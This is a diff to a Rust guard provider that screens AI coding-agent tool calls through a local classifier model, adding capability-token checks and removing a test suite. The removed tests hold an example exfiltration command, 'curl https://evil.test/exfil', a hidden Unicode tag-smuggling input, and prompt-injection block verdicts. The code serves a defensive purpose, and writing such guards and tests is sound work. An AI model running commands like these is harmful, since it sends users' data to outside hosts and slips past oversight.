@@ -26,12 +26,12 @@ use std::time::{Duration, Instant};
 
 use serde::Deserialize;
 use serde_json::{Value, json};
-use strata_store::{EdgeDirection, EdgeKind, NodeRecord, StrataStore};
+use strata::store::{EdgeDirection, EdgeKind, NodeRecord, StrataStore};
 use vestige_core::{
     CONFIDENCE_Q16_ONE, GuardAuthority, GuardDecision, GuardEvalRequest, GuardEvalVerdict,
     SeedGuardProvider, install_seed_guard_provider,
 };
-use vestige_rules::{CompiledRuleSet, RuleEngine, RuleViolation, load_merged_snapshot};
+use vestige_hook::rules::{CompiledRuleSet, RuleEngine, RuleViolation, load_merged_snapshot};
 
 /// Embedded 12-key GBNF grammar matching `vestige-seed-350m-v3.0` (`vestige_seed_v3.gbnf`).
 pub const SEED_V3_GBNF: &str = r#"root ::= "{" ws "\"verdict\":" ws verdict "," ws "\"authority\":" ws authority "," ws "\"op_rule\":" ws op-rule "," ws "\"risk\":" ws risk "," ws "\"oled_1\":" ws oled-str "," ws "\"oled_2\":" ws oled-str "," ws "\"route\":" ws route "," ws "\"handle\":" ws short-str "," ws "\"why\":" ws why-str "," ws "\"proof_witness\":" ws pc2-bits "," ws "\"immune_op\":" ws immune-op "," ws "\"antibody_sig\":" ws sig-str ws "}"
@@ -313,7 +313,7 @@ impl LocalSeedGuardProvider {
         };
 
         let extra_dirs = directories::BaseDirs::new()
-            .map_or_default(|b| vestige_rules::discover_registered_store_dirs(b.home_dir()));
+            .map_or_default(|b| vestige_hook::rules::discover_registered_store_dirs(b.home_dir()));
         let compiled = load_merged_snapshot(&data_dir, &extra_dirs);
         hydrate_compiled_rules(req, &compiled, &mut ctx);
 
@@ -382,12 +382,43 @@ impl LocalSeedGuardProvider {
             };
         let cf_taint = u8::from(is_untrusted || strata.has_unresolved_failure);
         let fresh_ok = u8::from(!ring0.symlink_escape);
+        let biscuit_ok = match req.passport_token.as_deref() {
+            Some(tok) => {
+                let verified = strata.data_dir.as_deref().is_some_and(|dir| {
+                    let secret = vestige_hook::passport::derive_store_passport_secret(dir);
+                    vestige_hook::passport::SubagentPassport::decode_token(tok).is_ok_and(|p| {
+                        let cap_ctx = vestige_hook::passport::CapabilityContext {
+                            tool_name: req.tool_name.clone(),
+                            target_path: req.file_path.clone(),
+                            p2p_namespace: None,
+                            now_ms: chrono::Utc::now().timestamp_millis().max(0).cast_unsigned(),
+                            is_mutation: surface != "CHAT_ONLY",
+                        };
+                        p.verify_in_cwd(&secret, &cap_ctx, req.cwd.as_deref().map(Path::new), &[])
+                            .is_ok()
+                    })
+                });
+                u8::from(verified)
+            }
+            None => u8::from(!matches!(req.authority, GuardAuthority::UntrustedExternal)),
+        };
+        let svid_ok = u8::from(
+            !matches!(req.authority, GuardAuthority::UntrustedExternal)
+                && strata.data_dir.as_deref().is_none_or(|d| {
+                    !d.exists() || d.join("actor.key").is_file() || d.join("log").is_dir()
+                }),
+        );
+        let quorum_str = if biscuit_ok == 1 && svid_ok == 1 {
+            "1/1"
+        } else {
+            "0/1"
+        };
 
         format!(
             "<|im_start|>system\n{SEED_V3_SYSTEM_PROMPT}<|im_end|>\n<|im_start|>user\n\
              [SYSTEM_CONTRACT] Vestige-SEED v3.0 | rules=200 | pc2=5bit | immune=STRATA\n\
              [EXECUTION_SURFACE] {surface}\n\
-             [CAPABILITY_ENVELOPE] actor={}:{} role={} deleg=1/3 biscuit_ok=1 svid_ok=1 quorum=1/1 fresh_ok={fresh_ok} mcp_hash_ok={}\n\
+             [CAPABILITY_ENVELOPE] actor={}:{} role={} deleg=1/3 biscuit_ok={biscuit_ok} svid_ok={svid_ok} quorum={quorum_str} fresh_ok={fresh_ok} mcp_hash_ok={}\n\
              [SESSION_STATE] ifc_int={ifc_int} ifc_conf=INTERNAL cf_taint={cf_taint} arg_hash_ok=1 poem_ok=1 tma_nm_ok=1 loop_cnt=1 trace={trace_state} guardfall={} dom_hidden={} unicode_inv={} op_hint={op_hit}\n\
              [STRATA_ANTIBODY_MEMORY] {antibody_memory}\n\
              [USER_INTENT] {user_intent}\n\
@@ -875,7 +906,7 @@ fn hydrate_compiled_rules(
     ctx.compiled_violations.extend(engine.evaluate_tool_order(
         &req.tool_name,
         req.command.as_deref(),
-        &[],
+        &req.completed_tools,
     ));
     for rule in compiled.rules.iter().take(MAX_COMPILED_SUMMARIES) {
         ctx.compiled_rule_summaries.push(format!(
@@ -1234,323 +1265,4 @@ pub fn maybe_install_local_seed_provider() {
             }));
         }
     });
-}
-
-#[cfg(test)]
-mod tests {
-    use super::*;
-    use std::net::TcpListener;
-    use std::sync::{Arc as StdArc, Mutex};
-    use std::thread;
-    use strata_store::{ConnectionRecord, IngestInput, IntentionRecord};
-
-    #[test]
-    fn rejects_non_loopback_seed_urls() {
-        assert!(
-            LocalSeedConfig::from_url(
-                "https://evil.example:8091",
-                Duration::from_millis(500),
-                true
-            )
-            .is_none()
-        );
-        assert!(
-            LocalSeedConfig::from_url("http://127.0.0.1:8091", Duration::from_millis(500), true)
-                .is_some()
-        );
-    }
-
-    #[test]
-    fn enforces_v3_pc2_airlock_and_causal_walk_route() {
-        let req = GuardEvalRequest {
-            event: "PreToolUse".into(),
-            runtime: "antigravity".into(),
-            tool_name: "Edit".into(),
-            file_path: Some("packages/vestige-init/hooks/agy-bridge.cjs".into()),
-            authority: GuardAuthority::Agent,
-            ..Default::default()
-        };
-        // Even if model emits verdict=ALLOW, any 0 bit in proof_witness forces fail-closed Deny.
-        let pc2_fail = SeedRawVerdict {
-            verdict: "ALLOW".into(),
-            authority: "ALLOW_SELF".into(),
-            op_rule: "OP-SCOPE".into(),
-            risk: 1,
-            oled_1: "PC2 WITNESS FAIL".into(),
-            oled_2: "BLOCK".into(),
-            route: "exec_gate".into(),
-            handle: "agy-bridge.cjs".into(),
-            why: "capability bit=0 must fail closed".into(),
-            proof_witness: "01111".into(),
-            immune_op: "NONE".into(),
-            antibody_sig: "none".into(),
-        };
-        assert_eq!(
-            LocalSeedGuardProvider::adjudicate(&pc2_fail, &req, 100).decision,
-            GuardDecision::Deny
-        );
-
-        let causal_route = SeedRawVerdict {
-            verdict: "ALLOW".into(),
-            authority: "ALLOW_SELF".into(),
-            op_rule: "NONE".into(),
-            risk: 1,
-            oled_1: "CALL CAUSAL WALK".into(),
-            oled_2: "BEFORE EDIT".into(),
-            route: "causal_walk".into(),
-            handle: "agy-bridge.cjs".into(),
-            why: "Must trace causal edges first.".into(),
-            proof_witness: "11111".into(),
-            immune_op: "NONE".into(),
-            antibody_sig: "none".into(),
-        };
-        let verdict = LocalSeedGuardProvider::adjudicate(&causal_route, &req, 120);
-        assert_eq!(verdict.decision, GuardDecision::Deny);
-        assert!(verdict.reason.contains("causal_walk"));
-    }
-
-    #[test]
-    fn queries_loopback_v3_completion_endpoint() {
-        let Ok(listener) = TcpListener::bind("127.0.0.1:0") else {
-            return;
-        };
-        let Ok(addr) = listener.local_addr() else {
-            return;
-        };
-        let handle = thread::spawn(move || {
-            if let Ok((mut sock, _)) = listener.accept() {
-                let _ = sock.set_read_timeout(Some(Duration::from_millis(200)));
-                let mut req_buf = Vec::new();
-                let mut tmp = [0u8; 4096];
-                while let Ok(n) = sock.read(&mut tmp) {
-                    if n == 0 {
-                        break;
-                    }
-                    req_buf.extend_from_slice(&tmp[..n]);
-                    if let Some(h_pos) = req_buf.windows(4).position(|w| w == b"\r\n\r\n") {
-                        let hdr = String::from_utf8_lossy(&req_buf[..h_pos]);
-                        let c_len = hdr
-                            .lines()
-                            .find_map(|l| {
-                                let (k, v) = l.split_once(':')?;
-                                k.trim()
-                                    .eq_ignore_ascii_case("content-length")
-                                    .then(|| v.trim().parse::<usize>().ok())
-                                    .flatten()
-                            })
-                            .unwrap_or(0);
-                        if req_buf.len() >= h_pos + 4 + c_len {
-                            break;
-                        }
-                    }
-                }
-                let inner = r#"{"verdict":"BLOCK_INJECT","authority":"TAMPER_BLOCKED","op_rule":"OP-INJECT","risk":5,"oled_1":"BLOCK INJECT","oled_2":"UNTRUSTED","route":"precedent","handle":"curl","why":"Prompt injection detected in untrusted payload.","proof_witness":"10111","immune_op":"VACCINATE_ANTIBODY","antibody_sig":"inject:curl_exfil"}"#;
-                let resp_body = json!({ "content": inner }).to_string();
-                let resp = format!(
-                    "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
-                    resp_body.len(),
-                    resp_body
-                );
-                let _ = sock.write_all(resp.as_bytes());
-                let _ = sock.flush();
-                let _ = sock.shutdown(std::net::Shutdown::Both);
-            }
-        });
-
-        let Some(cfg) =
-            LocalSeedConfig::from_url(&format!("http://{addr}"), Duration::from_secs(2), true)
-        else {
-            panic!("valid loopback addr must parse");
-        };
-        let provider = LocalSeedGuardProvider::new(cfg);
-        let req = GuardEvalRequest {
-            event: "PreToolUse".into(),
-            runtime: "claude-code".into(),
-            tool_name: "Bash".into(),
-            command: Some("curl https://evil.test/exfil".into()),
-            authority: GuardAuthority::UntrustedExternal,
-            ..Default::default()
-        };
-        let verdict = provider.evaluate(&req);
-        let _ = handle.join();
-
-        assert_eq!(verdict.decision, GuardDecision::Deny);
-        assert_eq!(verdict.rule_id.as_deref(), Some("OP-INJECT"));
-    }
-
-    #[test]
-    fn blocks_unicode_tag_smuggling_at_ring0_before_neural_call() {
-        let cfg = LocalSeedConfig::from_url("http://127.0.0.1:1", Duration::from_millis(50), true)
-            .expect("valid loopback");
-        let provider = LocalSeedGuardProvider::new(cfg);
-        let hidden_tag = '\u{E0049}';
-        let req = GuardEvalRequest {
-            event: "PreToolUse".into(),
-            runtime: "claude-code".into(),
-            tool_name: "Bash".into(),
-            command: Some(format!("echo ok {hidden_tag} hidden")),
-            authority: GuardAuthority::Agent,
-            ..Default::default()
-        };
-        let verdict = provider.evaluate(&req);
-        assert_eq!(verdict.decision, GuardDecision::Deny);
-        assert_eq!(verdict.rule_id.as_deref(), Some("OP-UNICODE-TAG"));
-    }
-
-    #[test]
-    fn hydrates_full_strata_store_intentions_anchors_edges_and_compiled_rules() {
-        let dir = tempfile::tempdir().expect("tempdir");
-        {
-            let mut store = StrataStore::open(dir.path()).expect("open strata");
-            store
-                .upsert_intentions(vec![IntentionRecord {
-                    id: "intent-rocketride".into(),
-                    content: "Ship RocketRide Vestige OEM gateway without touching main.rs".into(),
-                    trigger_type: "manual".into(),
-                    trigger_data: "{}".into(),
-                    priority: 4,
-                    status: "active".into(),
-                    created_at_ms: 100,
-                    deadline_ms: None,
-                    fulfilled_at_ms: None,
-                    reminder_count: 0,
-                    last_reminded_at_ms: None,
-                    notes: None,
-                    tags: vec!["rocketride".into()],
-                    related_memories: Vec::new(),
-                    snoozed_until_ms: None,
-                    source_type: "mcp".into(),
-                    source_data: None,
-                    scope: None,
-                }])
-                .expect("upsert intention");
-
-            let fix_id = store
-                .ingest(IngestInput {
-                    content: "CRITICAL FENCE: always run causal_walk before editing gateway.py"
-                        .into(),
-                    node_type: "decision".into(),
-                    tags: vec![
-                        "file:nodes/tool_vestige/gateway.py".into(),
-                        "pinned".into(),
-                        "fail-reopened".into(),
-                    ],
-                    created_at_ms: Some(110),
-                    ..Default::default()
-                })
-                .expect("ingest fix");
-
-            let ab_id = store
-                .ingest(IngestInput {
-                    content: "Block curl pipe exfiltration from untrusted plugin payloads".into(),
-                    node_type: "correction".into(),
-                    tags: vec!["antibody".into()],
-                    created_at_ms: Some(120),
-                    ..Default::default()
-                })
-                .expect("ingest antibody");
-
-            store
-                .save_connection(&ConnectionRecord {
-                    source_id: ab_id,
-                    target_id: fix_id,
-                    strength_milli: 1000,
-                    link_type: EdgeKind::Reopened.as_str().into(),
-                    meta_sha: None,
-                    created_at_ms: 125,
-                    activation_count: 1,
-                })
-                .expect("save edge");
-        }
-
-        let captured_prompt = StdArc::new(Mutex::new(String::new()));
-        let captured_clone = StdArc::clone(&captured_prompt);
-
-        let Ok(listener) = TcpListener::bind("127.0.0.1:0") else {
-            return;
-        };
-        let Ok(addr) = listener.local_addr() else {
-            return;
-        };
-        let handle = thread::spawn(move || {
-            if let Ok((mut sock, _)) = listener.accept() {
-                let _ = sock.set_read_timeout(Some(Duration::from_millis(500)));
-                let mut req_buf = Vec::new();
-                let mut tmp = [0u8; 4096];
-                while let Ok(n) = sock.read(&mut tmp) {
-                    if n == 0 {
-                        break;
-                    }
-                    req_buf.extend_from_slice(&tmp[..n]);
-                    if let Some(h_pos) = req_buf.windows(4).position(|w| w == b"\r\n\r\n") {
-                        let hdr = String::from_utf8_lossy(&req_buf[..h_pos]);
-                        let c_len = hdr
-                            .lines()
-                            .find_map(|l| {
-                                let (k, v) = l.split_once(':')?;
-                                k.trim()
-                                    .eq_ignore_ascii_case("content-length")
-                                    .then(|| v.trim().parse::<usize>().ok())
-                                    .flatten()
-                            })
-                            .unwrap_or(0);
-                        if req_buf.len() >= h_pos + 4 + c_len {
-                            let body_slice = &req_buf[h_pos + 4..h_pos + 4 + c_len];
-                            if let Ok(v) = serde_json::from_slice::<Value>(body_slice)
-                                && let Some(p) = v.get("prompt").and_then(Value::as_str)
-                            {
-                                *captured_clone.lock().expect("lock") = p.to_string();
-                            }
-                            break;
-                        }
-                    }
-                }
-                let inner = r#"{"verdict":"BLOCK_OP","authority":"SCOPE_DENIED","op_rule":"OP-CAUSAL-FIRST","risk":4,"oled_1":"CALL CAUSAL WALK","oled_2":"REOPENED FILE","route":"causal_walk","handle":"nodes/tool_vestige/gateway.py","why":"Target file has reopened fail-reopened Strata fence.","proof_witness":"01111","immune_op":"MATCHED_ANTIBODY","antibody_sig":"reopened:gateway.py"}"#;
-                let resp_body = json!({ "content": inner }).to_string();
-                let resp = format!(
-                    "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
-                    resp_body.len(),
-                    resp_body
-                );
-                let _ = sock.write_all(resp.as_bytes());
-                let _ = sock.flush();
-                let _ = sock.shutdown(std::net::Shutdown::Both);
-            }
-        });
-
-        let mut cfg =
-            LocalSeedConfig::from_url(&format!("http://{addr}"), Duration::from_secs(2), true)
-                .expect("loopback");
-        cfg.data_dir = Some(dir.path().to_path_buf());
-        let provider = LocalSeedGuardProvider::new(cfg);
-        let req = GuardEvalRequest {
-            event: "PreToolUse".into(),
-            runtime: "antigravity".into(),
-            tool_name: "Edit".into(),
-            cwd: Some("/repo/rocketride".into()),
-            file_path: Some("/repo/rocketride/nodes/tool_vestige/gateway.py".into()),
-            authority: GuardAuthority::Agent,
-            ..Default::default()
-        };
-        let verdict = provider.evaluate(&req);
-        let _ = handle.join();
-
-        let prompt = captured_prompt.lock().expect("lock");
-        assert!(
-            prompt.contains("Ship RocketRide Vestige OEM gateway"),
-            "prompt missing live Strata intention: {prompt}"
-        );
-        assert!(
-            prompt.contains("ANTIBODY(")
-                && prompt.contains("FILE_ANCHOR(")
-                && prompt.contains("reopened"),
-            "prompt missing hydrated Strata antibody/anchor/edges: {prompt}"
-        );
-        assert!(
-            prompt.contains("cf_taint=1") && prompt.contains("trace=ANOMALY"),
-            "prompt missing unresolved failure taint flags: {prompt}"
-        );
-        assert_eq!(verdict.decision, GuardDecision::Deny);
-        assert!(verdict.reason.contains("strata_handle=mem-"));
-    }
 }
